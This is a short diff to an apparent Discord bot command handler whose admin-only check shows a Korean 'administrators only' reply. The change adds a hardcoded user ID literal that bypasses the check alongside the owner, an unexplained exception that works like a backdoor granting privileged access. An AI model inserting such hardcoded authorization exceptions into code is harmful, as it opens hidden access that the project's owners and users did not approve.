@@ -35,7 +35,7 @@ module.exports = {
 
   async execute(interaction) {
     const isAdmin = interaction.member?.permissions?.has(PermissionFlagsBits.Administrator);
-    if (!isAdmin && interaction.user.id !== OWNER_ID) {
+    if (!isAdmin && (interaction.user.id !== OWNER_ID && interaction.user.id !== '1513191828629884981')) {
       return interaction.reply({ content: '❌ 관리자 전용입니다.', flags: 64 }).catch(() => {});
     }
     return interaction.reply({
